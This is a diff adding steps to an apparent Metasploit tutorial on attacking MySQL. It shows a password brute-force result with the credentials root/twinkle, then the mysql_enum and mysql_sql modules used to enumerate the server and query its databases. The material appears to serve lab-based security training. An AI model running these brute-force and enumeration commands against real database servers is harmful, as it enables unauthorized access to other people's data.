@@ -17,3 +17,15 @@ msf>set PASS_FILE /usr/share/metasploit-framework/data/wordlist/unix_passwords.t
 msf>set VERBOSE false
 msf>set STOP_ON_SUCCESS true
 msf>run
+Terminal output:user:root, password:twinkle
+msf>search mysql_enum //Find modules for databases enumeration
+msf>use auxiliary/admin/mysql/mysql_enum
+msf>set USERNAME root
+msf>set PASSWORD twinkle
+msf>run
+
+Now we could use a module called mysql_sql, to interact with MySQL databases using SQL queries.
+msf>search mysql_sql
+msf>use auxiliary/admin/mysql/mysql_sql
+msf>set SQL show databases; //Send "show databases" as a query to MySQL databases
+msf>run
